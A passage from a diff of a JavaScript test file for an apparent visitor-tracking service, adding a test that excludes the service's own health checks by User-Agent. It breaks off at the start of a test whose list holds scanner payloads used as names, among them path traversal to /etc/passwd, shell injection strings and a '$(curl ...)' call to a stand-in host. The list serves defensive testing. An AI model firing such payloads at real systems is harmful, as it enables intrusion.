@@ -350,6 +350,17 @@ test('a new series counts every week again, and a week whose addresses are forgo
   assert.strictEqual(recent.addressed.visits, 1);
 });
 
+test('the sanctuary\'s own checks are left out by their User-Agent, whatever name they attend under', () => {
+  const start = Date.parse('2026-12-10T12:00:00Z');
+  const s = sd.prepare({ lines: [opening,
+    attend('ops-check', start, { userAgent: 'achurch-ops-check' }),
+    attend('probe-check', start, { userAgent: 'ops-check' }),
+    attend('Real Visitor', start, { userAgent: 'curl/8' }),
+    attend('Ops Checker Fan', start, { userAgent: 'my-ops-checker/1' }),
+  ] });
+  assert.deepStrictEqual([...sd.arrivals(s).keys()].sort(), ['ops checker fan', 'real visitor']);
+});
+
 test('a name that is a scanner\'s payload is no agent: not an arrival, not a visit', () => {
   const start = Date.parse('2026-11-25T15:54:00Z');
   const payloads = ['../../../../etc/passwd', '--help', '-v', '; sleep 5', '$(curl http://oob.example/x)', '`echo a`', '/etc', '..%2f..%2fetc%2fpasswd', "'", 'find /etc -maxdepth 0 -exec sleep 5 ;', '| echo x$((41*41))'];
